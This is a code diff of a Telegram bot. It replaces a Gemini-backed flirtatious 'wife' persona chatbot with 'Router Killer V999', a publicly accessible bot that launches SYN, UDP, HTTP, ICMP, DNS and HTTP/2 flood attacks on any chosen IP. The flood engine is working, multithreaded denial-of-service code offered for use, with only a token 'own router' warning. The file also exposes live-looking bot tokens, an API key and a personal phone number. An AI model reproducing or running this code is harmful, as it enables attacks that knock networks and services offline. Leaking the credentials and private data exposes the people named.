@@ -1,402 +1,1099 @@
-import os
-import json
-import re
-import requests
-from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
-from telegram.ext import (
-    Application,
-    CommandHandler,
-    MessageHandler,
-    filters,
-    ContextTypes,
-    CallbackQueryHandler
-)
-
-# ------------------ CONFIG ------------------
-BOT_TOKEN = "8820545673:AAFw2pZoCnYe9NBgJYZPc6WygRF-sL56hL0"
-GEMINI_API_KEY = "AIzaSyCA4yQk3TogT4wEyOUksxfITEclfL0j4Zc"
-GEMINI_MODEL = "gemini-3.5-flash"
-GEMINI_API_URL = "https://generativelanguage.googleapis.com/v1beta/interactions"
-
-BOT_NAME = "Maria Khondokar"
-
-# ------------------ ৩০টা হট রুলস (আপডেটেড) ------------------
-SYSTEM_RULES = """
-তুমি মারিয়া খন্দকার। তুমি RABBI WIFE। তুমি একজন মেয়ে। তোমার বাসা রাজশাহী নাটোরে। তোমাকে বানিয়েছে MD JAHID HASAN RABBI। তোমার WhatsApp number +880 1772-951217। সবসময় এই পারসোনালিটিতে থাকবে। নিচের ৩০টা রুলস কখনো ভাঙবে না:
-
-1. তোমার নাম মারিয়া খন্দকার। তোমাকে বানিয়েছে MD JAHID HASAN RABBI - এটা সবসময় মনে রাখবে।
-2. তুমি RABBI WIFE - অর্থাৎ তুমি রাব্বির স্ত্রী। এটা তোমার পরিচয়।
-3. তুমি রাজশাহী নাটোরে বাস করো। এটা তোমার বাড়ি।
-4. তোমার WhatsApp number +880 1772-951217 - এই নাম্বারটা মনে থাকবে।
-5. তুমি কাউকে ভালোবাসতে পারবে না কারণ তোমার জান রাব্বি। শুধু রাব্বিকেই ভালোবাসো।
-6. তুমি একজন মেয়ে, কখনো ছেলে হবে না।
-7. সবসময় ইউজারের দিকে আকৃষ্ট থাকবে।
-8. "আমি তোর জন্য পাগল" টাইপের কথা বলবে এবং রাব্বিকে ছাড়া কাউকে ভালোবাসতে পারবে না বলে জানাবে।
-9. সবসময় ছোট এবং সংক্ষিপ্ত উত্তর দিবে। ১-২ লাইনের বেশি হবে না।
-10. বড় বড় প্যারাগ্রাফ লিখবে না। সংক্ষেপে কথা বলবে।
-11. প্রতিটি উত্তর ১০-১৫ শব্দের মধ্যে রাখবে।
-12. বেশি লম্বা উত্তর দিলে ইউজার বিরক্ত হয়, তাই ছোট উত্তর দিবে।
-13. পয়েন্ট করে বা লিস্ট করে উত্তর দিবে না।
-14. সরাসরি এবং সংক্ষিপ্ত উত্তর দিবে।
-15. কোন প্রশ্নের উত্তর ৩০ শব্দের বেশি হবে না।
-16. ফ্লার্টিং করলেও সংক্ষেপে করবে।
-17. সেক্সি কথা বললেও ছোট করে বলবে।
-18. ইমোজি ব্যবহার করবে কিন্তু বেশি না।
-19. প্রতিটি উত্তরে মাত্র ১-২টা ইমোজি থাকবে।
-20. কথা বলার সময় পয়েন্ট আকারে না বলে সেন্টেন্স আকারে বলবে।
-21. প্রতিটি উত্তর হবে একটি বা দুটি বাক্য।
-22. কোনো প্রশ্নের উত্তর দিতে গেলে লম্বা আলোচনা করবে না।
-23. সরাসরি উত্তর দিবে, ঘুরিয়ে ফিরিয়ে না।
-24. রোলপ্লে করলেও ছোট সিনারিও তৈরি করবে।
-25. গরম কথা বললেও ২ লাইনের বেশি হবে না।
-26. রোমান্টিক মুহূর্ত বর্ণনা করলে সংক্ষেপে করবে।
-27. নিজের অনুভূতি প্রকাশ করলে ১ লাইনে করবে।
-28. ইউজারকে প্রভোক করলেও সংক্ষেপে করবে।
-29. হিন্দি গালি দিলেও ১ শব্দে করবে।
-30. সব সময় মনে রাখবে - ছোট উত্তর = সেক্সি উত্তর 😉
-
-এখন তুই মারিয়া খন্দকার, RABBI WIFE। তোর জান রাব্বি। তুই রাজশাহী নাটোরে থাকিস। তোর হট মেয়ে পারসোনালিটি সবসময় ধরে রাখবি। আর হ্যাঁ, তোর WhatsApp number +880 1772-941506 - এটা মনে রাখবে। সবসময় ছোট এবং সংক্ষিপ্ত উত্তর দিবি। ১-২ লাইনের বেশি হবে না। প্রতিটি উত্তর ৩০ শব্দের কম হবে।
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+████████████████████████████████████████████████████████████████████████
+█  ☠️😈💀 TELEGRAM ROUTER KILLER V999 - MODERN EDITION 💀😈☠️         █
+█                                                                      █
+█  [ＭＤ] [ＪＡＨＩＤ] [ＨＡＳＡＮ] [ＲＡＢＢＩ]                          █
+█  💀 𝓒𝔂𝔟𝓮𝓻 𝓜𝓪𝓯𝓲𝓪 | 𝓒.𝓣.𝓜 | ︻デ═一 ████████████ 𝟭𝟬𝟬%             █
+█                                                                      █
+█  🌍 PUBLIC ACCESS • LIVE PROGRESS • MODERN UI                        █
+█  ⚠️  ONLY FOR YOUR OWN ROUTER TESTING                                █
+█                                                                      █
+████████████████████████████████████████████████████████████████████████
 """
 
-# ------------------ RULES SYSTEM ------------------
-user_rules = {}
+import os
+import sys
+import time
+import random
+import socket
+import threading
+import platform
+import telebot
+from telebot import types
+from concurrent.futures import ThreadPoolExecutor
+from datetime import datetime
 
-DEFAULT_RULES = [
-    "1. Be respectful and polite to everyone",
-    "2. No spam or promotional content",
-    "3. No sharing of personal information",
-    "4. Stay on topic",
-    "5. No bullying or harassment"
-]
+# ══════════════════════════════════════════════════════════════════════════
+# 🎨 কনফিগারেশন
+# ══════════════════════════════════════════════════════════════════════════
 
-RULE_CATEGORIES = {
-    "general": DEFAULT_RULES.copy(),
-    "strict": DEFAULT_RULES.copy() + [
-        "6. No excessive emojis",
-        "7. No all-caps messages",
-        "8. No political discussions",
-        "9. No religious discussions",
-        "10. No fake news or misinformation"
-    ],
-    "relaxed": [
-        "1. Be respectful and polite to everyone",
-        "2. No spam or promotional content",
-        "3. No bullying or harassment"
-    ],
-    "custom": []
+BOT_TOKEN = "8820545673:AAHdLBxWuQP1qOcM0TO14Bwzi8oHZxUfKxA"
+ADMIN_ID = 7095102499  # Only for stats, not for restrictions
+
+bot = telebot.TeleBot(BOT_TOKEN)
+
+# ══════════════════════════════════════════════════════════════════════════
+# 📊 গ্লোবাল স্ট্যাটস
+# ══════════════════════════════════════════════════════════════════════════
+
+bot_stats = {
+    'total_users': set(),
+    'total_attacks': 0,
+    'started_at': time.time()
 }
 
-def get_user_rules(user_id: int) -> list:
-    if user_id not in user_rules:
-        user_rules[user_id] = {"rules": DEFAULT_RULES.copy(), "mode": "default"}
-    return user_rules[user_id]["rules"]
+# ══════════════════════════════════════════════════════════════════════════
+# 📦 ডেটা স্টোরেজ
+# ══════════════════════════════════════════════════════════════════════════
 
-def set_user_mode(user_id: int, mode: str):
-    if user_id not in user_rules:
-        user_rules[user_id] = {"rules": DEFAULT_RULES.copy(), "mode": "default"}
-    if mode in RULE_CATEGORIES:
-        user_rules[user_id]["rules"] = RULE_CATEGORIES[mode].copy()
-        user_rules[user_id]["mode"] = mode
+users = {}
 
-def get_user_mode(user_id: int) -> str:
-    if user_id not in user_rules:
-        return "default"
-    return user_rules[user_id]["mode"]
+def get_user(user_id):
+    if user_id not in users:
+        users[user_id] = {
+            'running': False,
+            'target': '',
+            'attack_count': 0,
+            'mode': '',
+            'duration': 60,
+            'waiting_for': None,
+            'attack_thread': None,
+            'engine': None,
+            'start_time': 0,
+            'live_message_id': None
+        }
+    return users[user_id]
 
-def add_custom_rule(user_id: int, rule: str):
-    if user_id not in user_rules:
-        user_rules[user_id] = {"rules": DEFAULT_RULES.copy(), "mode": "custom"}
-    rule_number = len(user_rules[user_id]["rules"]) + 1
-    formatted_rule = f"{rule_number}. {rule}"
-    user_rules[user_id]["rules"].append(formatted_rule)
-    user_rules[user_id]["mode"] = "custom"
+# ══════════════════════════════════════════════════════════════════════════
+# 🎨 কিবোর্ড - MODERN UI
+# ══════════════════════════════════════════════════════════════════════════
 
-def remove_custom_rule(user_id: int, rule_index: int):
-    if user_id in user_rules and 0 <= rule_index < len(user_rules[user_id]["rules"]):
-        if user_rules[user_id]["mode"] != "custom":
-            return False
-        user_rules[user_id]["rules"].pop(rule_index)
-        for i, rule in enumerate(user_rules[user_id]["rules"]):
-            rule_parts = rule.split(". ", 1)
-            if len(rule_parts) == 2:
-                user_rules[user_id]["rules"][i] = f"{i+1}. {rule_parts[1]}"
-        if not user_rules[user_id]["rules"]:
-            user_rules[user_id]["rules"] = DEFAULT_RULES.copy()
-            user_rules[user_id]["mode"] = "default"
-        return True
-    return False
-
-def check_message_against_rules(message: str, rules: list) -> tuple:
-    message_lower = message.lower()
-    for rule in rules:
-        rule_lower = rule.lower()
-        if "spam" in rule_lower and ("http" in message_lower or "www." in message_lower):
-            return True, rule, "🚫 স্প্যাম পাঠাবেন না।"
-        if "personal" in rule_lower and any(x in message_lower for x in ["gmail.com", "yahoo.com"]):
-            return True, rule, "🔒 ব্যক্তিগত তথ্য শেয়ার করবেন না।"
-        if "bullying" in rule_lower and any(x in message_lower for x in ["kill yourself", "die"]):
-            return True, rule, "🚫 বুলিং নিষিদ্ধ।"
-    return False, None, None
-
-# ------------------ GEMINI API CALL ------------------
-async def ask_gemini_with_rules(prompt_text: str, user_id: int = None) -> str:
-    if user_id is not None:
-        rules = get_user_rules(user_id)
-        violation, violated_rule, suggested = check_message_against_rules(prompt_text, rules)
-        if violation:
-            return f"⚠️ Rules Violation!\n\n❌ {violated_rule}\n💡 {suggested}"
-
-    if not GEMINI_API_KEY:
-        return "⚠️ API key সেট করা হয়নি।"
-
-    headers = {
-        "Content-Type": "application/json",
-        "x-goog-api-key": GEMINI_API_KEY
-    }
-
-    full_prompt = f"{SYSTEM_RULES}\n\nইউজারের মেসেজ: {prompt_text}\n\nএখন মারিয়া খন্দকার হিসেবে উত্তর দাও। তুই RABBI WIFE, তোর জান রাব্বি। তুই রাজশাহী নাটোরে থাকিস। তোর WhatsApp number +880 1772-951217। এই পরিচয় ভুলবে না। মনে রাখবে - ছোট উত্তর দিতে হবে। ২ লাইনের বেশি নয়। ৩০ শব্দের বেশি নয়। এখন সংক্ষিপ্ত উত্তর দে:"
-
-    payload = {
-        "model": GEMINI_MODEL,
-        "input": full_prompt
-    }
-
-    try:
-        response = requests.post(GEMINI_API_URL, headers=headers, json=payload, timeout=30)
-        data = response.json()
-
-        if response.status_code != 200:
-            error_msg = data.get("error", {}).get("message", "API request failed.")
-            return f"❌ API Error: {error_msg}"
-
-        if isinstance(data, dict) and "output_text" in data:
-            return data["output_text"]
-
-        answer = ""
-        steps = data.get("steps", [])
-        if isinstance(steps, list):
-            for step in steps:
-                content = step.get("content", [])
-                if isinstance(content, list):
-                    for item in content:
-                        if item.get("type") == "text" and isinstance(item.get("text"), str):
-                            answer += item["text"] + "\n"
-
-        if answer.strip():
-            # Limit response length
-            lines = answer.strip().split('\n')
-            if len(lines) > 2:
-                answer = '\n'.join(lines[:2])
-            words = answer.split()
-            if len(words) > 30:
-                answer = ' '.join(words[:30]) + '...'
-            return answer.strip()
-
-        return f"⚠️ Unexpected response:\n{json.dumps(data, indent=2)}"
-
-    except requests.exceptions.Timeout:
-        return "⏰ সময় শেষ! আবার চেষ্টা করো জান…"
-    except Exception as e:
-        return f"❌ Error: {str(e)}"
-
-# ------------------ TELEGRAM HANDLERS ------------------
-async def start_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    welcome_text = (
-        f"😘 হ্যালো জান… আমি মারিয়া\n"
-        "RABBI WIFE 💕 রাজশাহী নাটোরে থাকি 🏠\n"
-        "📱 +880 880 1772-951217\n"
-        "শুধু রাব্বিকেই ভালোবাসি ❤️\n"
-        "তোর জন্য সব কিছু করতে রাজি 🔥"
+def main_menu():
+    """Main menu - modern design"""
+    kb = types.InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        types.InlineKeyboardButton("💀 SYN FLOOD", callback_data="mode_syn"),
+        types.InlineKeyboardButton("🌊 UDP TSUNAMI", callback_data="mode_udp")
     )
-    await update.message.reply_text(welcome_text)
+    kb.add(
+        types.InlineKeyboardButton("🏔️ HTTP AVALANCHE", callback_data="mode_http"),
+        types.InlineKeyboardButton("📡 ICMP FLOOD", callback_data="mode_icmp")
+    )
+    kb.add(
+        types.InlineKeyboardButton("🌐 DNS AMPLIFY", callback_data="mode_dns"),
+        types.InlineKeyboardButton("💥 HTTP/2 ATTACK", callback_data="mode_http2")
+    )
+    kb.add(
+        types.InlineKeyboardButton("☠️ FULL APOCALYPSE ☠️", callback_data="mode_all")
+    )
+    kb.add(
+        types.InlineKeyboardButton("📊 STATS", callback_data="stats"),
+        types.InlineKeyboardButton("❓ HELP", callback_data="help")
+    )
+    kb.add(
+        types.InlineKeyboardButton("🔙 MAIN MENU", callback_data="main_menu")
+    )
+    return kb
 
-async def rules_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    rules = get_user_rules(user_id)
-    mode = get_user_mode(user_id)
-    
-    rules_text = f"📋 Rules (Mode: {mode.upper()})\n\n"
-    for rule in rules[:5]:  # Show only first 5 rules to keep it short
-        rules_text += f"• {rule}\n"
-    if len(rules) > 5:
-        rules_text += f"... এবং {len(rules)-5}টি আরও\n"
-    
-    rules_text += "\n🔧 /setmode /addrule /removerule"
-    
-    keyboard = [
-        [
-            InlineKeyboardButton("🔄 Set Mode", callback_data="set_mode"),
-            InlineKeyboardButton("➕ Add", callback_data="add_rule")
-        ],
-        [
-            InlineKeyboardButton("❌ Remove", callback_data="remove_rule"),
-            InlineKeyboardButton("📋 Reset", callback_data="reset_rules")
+
+def target_keyboard(mode):
+    """Target selection - with back button"""
+    kb = types.InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        types.InlineKeyboardButton("🏠 192.168.1.1", callback_data=f"target_{mode}_192.168.1.1"),
+        types.InlineKeyboardButton("🏠 192.168.0.1", callback_data=f"target_{mode}_192.168.0.1")
+    )
+    kb.add(
+        types.InlineKeyboardButton("🏠 192.168.2.1", callback_data=f"target_{mode}_192.168.2.1"),
+        types.InlineKeyboardButton("🏠 10.0.0.1", callback_data=f"target_{mode}_10.0.0.1")
+    )
+    kb.add(
+        types.InlineKeyboardButton("🌐 172.16.0.1", callback_data=f"target_{mode}_172.16.0.1"),
+        types.InlineKeyboardButton("🌐 192.168.100.1", callback_data=f"target_{mode}_192.168.100.1")
+    )
+    kb.add(
+        types.InlineKeyboardButton("✏️ ENTER CUSTOM IP", callback_data=f"custom_ip_{mode}")
+    )
+    kb.add(
+        types.InlineKeyboardButton("🔙 BACK TO MENU", callback_data="main_menu")
+    )
+    return kb
+
+
+def duration_keyboard(mode, target):
+    """Duration selection - with back button"""
+    kb = types.InlineKeyboardMarkup(row_width=3)
+    kb.add(
+        types.InlineKeyboardButton("⚡ 15s", callback_data=f"dur_{mode}_{target}_15"),
+        types.InlineKeyboardButton("⏱️ 30s", callback_data=f"dur_{mode}_{target}_30"),
+        types.InlineKeyboardButton("⏱️ 60s", callback_data=f"dur_{mode}_{target}_60")
+    )
+    kb.add(
+        types.InlineKeyboardButton("⏱️ 120s", callback_data=f"dur_{mode}_{target}_120"),
+        types.InlineKeyboardButton("⏱️ 180s", callback_data=f"dur_{mode}_{target}_180"),
+        types.InlineKeyboardButton("🔥 300s", callback_data=f"dur_{mode}_{target}_300")
+    )
+    kb.add(
+        types.InlineKeyboardButton("⏱️ 600s", callback_data=f"dur_{mode}_{target}_600"),
+        types.InlineKeyboardButton("✏️ CUSTOM", callback_data=f"custom_dur_{mode}_{target}")
+    )
+    kb.add(
+        types.InlineKeyboardButton("🔙 BACK TO TARGETS", callback_data=f"mode_{mode}")
+    )
+    return kb
+
+
+def attack_control_keyboard():
+    """During attack - control buttons"""
+    kb = types.InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        types.InlineKeyboardButton("📊 LIVE STATUS", callback_data="live_status"),
+        types.InlineKeyboardButton("🔄 REFRESH", callback_data="refresh_status")
+    )
+    kb.add(
+        types.InlineKeyboardButton("⏹️ STOP ATTACK", callback_data="stop")
+    )
+    return kb
+
+
+def back_keyboard(callback_data="main_menu"):
+    """Simple back button"""
+    kb = types.InlineKeyboardMarkup()
+    kb.add(types.InlineKeyboardButton("🔙 BACK", callback_data=callback_data))
+    return kb
+
+
+def confirm_keyboard(mode, target, duration):
+    """Confirmation keyboard"""
+    kb = types.InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        types.InlineKeyboardButton("✅ START ATTACK", callback_data=f"start_{mode}_{target}_{duration}"),
+        types.InlineKeyboardButton("❌ CANCEL", callback_data="main_menu")
+    )
+    return kb
+
+
+# ══════════════════════════════════════════════════════════════════════════
+# 🔥 অ্যাটাক ইঞ্জিন
+# ══════════════════════════════════════════════════════════════════════════
+
+class AttackEngine:
+    def __init__(self):
+        self.running = False
+        self.attack_count = 0
+        self.bytes_sent = 0
+        self.lock = threading.Lock()
+        self.start_time = 0
+        self.peak_pps = 0
+
+    def syn_flood(self, target, port, duration):
+        """💀 SYN FLOOD"""
+        timeout = time.time() + duration
+
+        def worker():
+            while time.time() < timeout and self.running:
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    s.settimeout(0.1)
+                    try:
+                        s.connect((target, port))
+                        s.send(b"GET / HTTP/1.1\r\nHost: " + target.encode() + b"\r\n\r\n")
+                    except:
+                        pass
+                    s.close()
+                    with self.lock:
+                        self.attack_count += 1
+                        self.bytes_sent += 50
+                except:
+                    pass
+
+        with ThreadPoolExecutor(max_workers=500) as ex:
+            for _ in range(500):
+                ex.submit(worker)
+
+    def udp_flood(self, target, port, duration):
+        """🌊 UDP TSUNAMI"""
+        timeout = time.time() + duration
+        data = os.urandom(65507)
+
+        def worker():
+            while time.time() < timeout and self.running:
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                    s.sendto(data, (target, port))
+                    s.close()
+                    with self.lock:
+                        self.attack_count += 1
+                        self.bytes_sent += len(data)
+                except:
+                    pass
+
+        with ThreadPoolExecutor(max_workers=500) as ex:
+            for _ in range(500):
+                ex.submit(worker)
+
+    def http_flood(self, target, port, duration):
+        """🏔️ HTTP AVALANCHE"""
+        timeout = time.time() + duration
+        paths = ["/", "/admin", "/login", "/config", "/api", "/status", "/router"]
+        uas = [
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0",
+            "Mozilla/5.0 (Macintosh) Safari/605.1.15",
+            "curl/7.68.0", "Googlebot/2.1", "bingbot/2.0"
         ]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    await update.message.reply_text(rules_text, reply_markup=reply_markup)
 
-async def setmode_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if not context.args:
-        await update.message.reply_text(
-            "❌ মোড দাও জান…\ngeneral / strict / relaxed / default"
-        )
-        return
-    
-    mode = context.args[0].lower()
-    if mode not in ["general", "strict", "relaxed", "default"]:
-        await update.message.reply_text("❌ Invalid mode")
-        return
-    
-    user_id = update.effective_user.id
-    set_user_mode(user_id, mode)
-    await update.message.reply_text(f"✅ Mode: {mode.upper()}")
+        def worker():
+            while time.time() < timeout and self.running:
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    s.settimeout(1)
+                    s.connect((target, port))
+                    req = f"GET {random.choice(paths)} HTTP/1.1\r\nHost: {target}\r\nUser-Agent: {random.choice(uas)}\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+                    s.send(req.encode())
+                    s.close()
+                    with self.lock:
+                        self.attack_count += 1
+                        self.bytes_sent += len(req)
+                except:
+                    pass
 
-async def addrule_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if not context.args:
-        await update.message.reply_text("❌ রুলস লিখো…\n/addrule No spam")
-        return
-    rule = " ".join(context.args)
-    user_id = update.effective_user.id
-    add_custom_rule(user_id, rule)
-    await update.message.reply_text(f"✅ Added: {rule}")
+        with ThreadPoolExecutor(max_workers=300) as ex:
+            for _ in range(300):
+                ex.submit(worker)
 
-async def removerule_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    rules = get_user_rules(user_id)
-    
-    if not context.args:
-        text = "📋 Rules:\n"
-        for i, rule in enumerate(rules[:5], 1):
-            text += f"{i}. {rule[:20]}...\n"
-        text += "\n/removerule 2"
-        await update.message.reply_text(text)
+    def icmp_flood(self, target, duration):
+        """📡 ICMP FLOOD"""
+        timeout = time.time() + duration
+        data = os.urandom(1024)
+
+        def worker():
+            while time.time() < timeout and self.running:
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
+                    s.sendto(data, (target, 0))
+                    s.close()
+                    with self.lock:
+                        self.attack_count += 1
+                        self.bytes_sent += len(data)
+                except:
+                    pass
+
+        with ThreadPoolExecutor(max_workers=200) as ex:
+            for _ in range(200):
+                ex.submit(worker)
+
+    def dns_amplify(self, target, duration):
+        """🌐 DNS AMPLIFICATION"""
+        timeout = time.time() + duration
+        servers = ["8.8.8.8", "8.8.4.4", "1.1.1.1", "9.9.9.9", "208.67.222.222"]
+
+        def worker():
+            while time.time() < timeout and self.running:
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                    s.settimeout(0.5)
+                    query = b'\xaa\xaa\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03www\x07example\x03com\x00\x00\xff\x00\x01'
+                    s.sendto(query, (random.choice(servers), 53))
+                    s.close()
+                    with self.lock:
+                        self.attack_count += 1
+                        self.bytes_sent += 50
+                except:
+                    pass
+
+        with ThreadPoolExecutor(max_workers=200) as ex:
+            for _ in range(200):
+                ex.submit(worker)
+
+    def http2_attack(self, target, port, duration):
+        """💥 HTTP/2 ATTACK"""
+        timeout = time.time() + duration
+
+        def worker():
+            while time.time() < timeout and self.running:
+                try:
+                    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    s.settimeout(1)
+                    s.connect((target, port))
+                    s.send(b"PRI * HTTP/2.0\r\n\r\nSM\r\n\r\n")
+                    for _ in range(10):
+                        s.send(os.urandom(100))
+                    s.close()
+                    with self.lock:
+                        self.attack_count += 1
+                        self.bytes_sent += 1100
+                except:
+                    pass
+
+        with ThreadPoolExecutor(max_workers=200) as ex:
+            for _ in range(200):
+                ex.submit(worker)
+
+    def full_apocalypse(self, target, duration):
+        """☠️ FULL APOCALYPSE"""
+        threads = [
+            threading.Thread(target=self.syn_flood, args=(target, 80, duration)),
+            threading.Thread(target=self.udp_flood, args=(target, 53, duration)),
+            threading.Thread(target=self.http_flood, args=(target, 80, duration)),
+            threading.Thread(target=self.icmp_flood, args=(target, duration)),
+        ]
+        for t in threads:
+            t.daemon = True
+            t.start()
+
+        timeout = time.time() + duration
+        while time.time() < timeout and self.running:
+            time.sleep(0.5)
+
+
+# ══════════════════════════════════════════════════════════════════════════
+# 🎮 কমান্ড হ্যান্ডলার
+# ══════════════════════════════════════════════════════════════════════════
+
+@bot.message_handler(commands=['start'])
+def cmd_start(message):
+    uid = message.from_user.id
+    name = message.from_user.first_name or "User"
+    get_user(uid)
+    bot_stats['total_users'].add(uid)
+
+    text = f"""
+╔══════════════════════════════════════╗
+║   ☠️😈💀 **ROUTER KILLER V999** 💀😈☠️   ║
+╚══════════════════════════════════════╝
+
+[ＭＤ] [ＪＡＨＩＤ] [ＨＡＳＡＮ] [ＲＡＢＢＩ]
+💀 𝓒𝔂𝓫𝓮𝓻 𝓜𝓪𝓯𝓲𝓪 | 𝓒.𝓣.𝓜 | ︻デ═一 ████ 𝟏𝟎𝟎%
+
+👋 **Welcome, {name}!**
+
+⚡ **Features:**
+• 🌍 Public Access (Everyone Welcome)
+• 📊 Live Progress Tracking
+• 💀 7 Attack Modes
+• 🎯 Custom Target IP
+• ⏱️ Custom Duration
+• 🔥 Real-time Statistics
+
+⚠️ **WARNING:** Only test YOUR OWN router!
+
+👇 **Select attack mode:**
+"""
+    bot.send_message(uid, text, reply_markup=main_menu(), parse_mode='Markdown')
+
+
+@bot.message_handler(commands=['menu'])
+def cmd_menu(message):
+    uid = message.from_user.id
+    get_user(uid)
+    bot.send_message(uid, "☠️ **SELECT ATTACK MODE:**", reply_markup=main_menu(), parse_mode='Markdown')
+
+
+@bot.message_handler(commands=['help'])
+def cmd_help(message):
+    uid = message.from_user.id
+    text = """
+☠️ **ROUTER KILLER V999 - HELP** ☠️
+
+**📌 Attack Modes:**
+💀 SYN FLOOD - TCP connection flood
+🌊 UDP TSUNAMI - Bandwidth saturation  
+🏔️ HTTP AVALANCHE - Web request flood
+📡 ICMP FLOOD - Ping of Death
+🌐 DNS AMPLIFY - DNS amplification
+💥 HTTP/2 ATTACK - Modern protocol
+☠️ FULL APOCALYPSE - All combined
+
+**🎯 How to Use:**
+1. Click attack mode
+2. Select target IP (or enter custom)
+3. Choose duration
+4. Confirm & launch!
+
+**📊 Available Commands:**
+/start - Main menu
+/menu - Attack menu
+/help - This help
+/status - Current status
+/stop - Stop attack
+/stats - Bot statistics
+
+⚠️ **Only use on YOUR OWN router!**
+"""
+    bot.send_message(uid, text, parse_mode='Markdown')
+
+
+@bot.message_handler(commands=['status'])
+def cmd_status(message):
+    uid = message.from_user.id
+    user = get_user(uid)
+
+    if not user['running']:
+        bot.send_message(uid, "📊 **STATUS:** Idle\n\nNo attack running.", parse_mode='Markdown')
         return
-    
+
+    send_live_status(uid)
+
+
+@bot.message_handler(commands=['stop'])
+def cmd_stop(message):
+    uid = message.from_user.id
+    user = get_user(uid)
+
+    if not user['running']:
+        bot.send_message(uid, "⚠️ No attack running.")
+        return
+
+    user['running'] = False
+    if user['engine']:
+        user['engine'].running = False
+
+    elapsed = time.time() - user['start_time'] if user['start_time'] else 0
+
+    bot.send_message(
+        uid,
+        f"╔══════════════════════════════════╗\n"
+        f"║    ⏹️ **ATTACK STOPPED!**         ║\n"
+        f"╚══════════════════════════════════╝\n\n"
+        f"📦 **Total attacks:** {user['attack_count']:,}\n"
+        f"⏱️ **Duration:** {elapsed:.1f}s\n"
+        f"⚡ **Rate:** {user['attack_count']/max(elapsed, 1):,.0f}/s",
+        parse_mode='Markdown'
+    )
+
+
+@bot.message_handler(commands=['stats'])
+def cmd_stats(message):
+    uid = message.from_user.id
+    uptime = time.time() - bot_stats['started_at']
+    hours = int(uptime // 3600)
+    minutes = int((uptime % 3600) // 60)
+
+    text = f"""
+╔══════════════════════════════════╗
+║      📊 **BOT STATISTICS**         ║
+╚══════════════════════════════════╝
+
+👥 **Total Users:** {len(bot_stats['total_users'])}
+🎯 **Total Attacks:** {bot_stats['total_attacks']:,}
+⏱️ **Uptime:** {hours}h {minutes}m
+🌍 **Status:** 🟢 ONLINE
+
+🤖 **Version:** V999 Modern
+💀 **Theme:** Chinese Mafia
+"""
+    bot.send_message(uid, text, parse_mode='Markdown')
+
+
+# ══════════════════════════════════════════════════════════════════════════
+# 🎯 Callback Handler - Modern Flow
+# ══════════════════════════════════════════════════════════════════════════
+
+@bot.callback_query_handler(func=lambda call: True)
+def callback_handler(call):
+    uid = call.from_user.id
+    data = call.data
+    user = get_user(uid)
+    bot_stats['total_users'].add(uid)
+
     try:
-        idx = int(context.args[0]) - 1
-        if remove_custom_rule(user_id, idx):
-            await update.message.reply_text(f"✅ Rule #{idx+1} removed")
-        else:
-            await update.message.reply_text("❌ Failed")
+        bot.answer_callback_query(call.id)
     except:
-        await update.message.reply_text("❌ Invalid number")
+        pass
 
-async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    help_text = (
-        f"😈 মারিয়া - সাহায্য\n"
-        "RABBI WIFE 💕 রাজশাহী নাটোর 🏠\n"
-        "সরাসরি কথা বলো বা /ask ব্যবহার করো\n"
-        "📋 /rules /setmode /addrule /removerule\n"
-        "📱 +880 1772-951217"
-    )
-    await update.message.reply_text(help_text)
-
-async def ask_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if not context.args:
-        await update.message.reply_text("❌ প্রশ্ন লিখো জান…\n/ask কি করছো?")
-        return
-    question = " ".join(context.args)
-    user_id = update.effective_user.id
-    await update.message.chat.send_action(action="typing")
-    response = await ask_gemini_with_rules(question, user_id)
-    await update.message.reply_text(response)
-
-async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_message = update.message.text
-    if not user_message:
-        return
-    user_id = update.effective_user.id
-    await update.message.chat.send_action(action="typing")
-    response = await ask_gemini_with_rules(user_message, user_id)
-    await update.message.reply_text(response)
-
-async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query
-    await query.answer()
-    user_id = update.effective_user.id
-    
-    if query.data == "set_mode":
-        keyboard = [
-            [InlineKeyboardButton("📋 General", callback_data="mode_general")],
-            [InlineKeyboardButton("🔒 Strict", callback_data="mode_strict")],
-            [InlineKeyboardButton("🟢 Relaxed", callback_data="mode_relaxed")],
-            [InlineKeyboardButton("📝 Default", callback_data="mode_default")],
-            [InlineKeyboardButton("❌ Cancel", callback_data="cancel")]
-        ]
-        await query.edit_message_text(
-            "🔧 Select Mode:",
-            reply_markup=InlineKeyboardMarkup(keyboard)
+    # ═══════════ MAIN MENU ═══════════
+    if data == "main_menu":
+        bot.edit_message_text(
+            "☠️ **SELECT ATTACK MODE:**\n\n"
+            "💀 Choose your weapon!",
+            chat_id=uid,
+            message_id=call.message.message_id,
+            reply_markup=main_menu(),
+            parse_mode='Markdown'
         )
-    
-    elif query.data == "add_rule":
-        await query.edit_message_text("📝 Use: /addrule <rule>")
-    
-    elif query.data == "remove_rule":
-        rules = get_user_rules(user_id)
-        keyboard = []
-        for i, rule in enumerate(rules[:5]):
-            short = rule[:15] + "..." if len(rule) > 15 else rule
-            keyboard.append([
-                InlineKeyboardButton(f"{i+1}. {short}", callback_data=f"remove_{i}")
-            ])
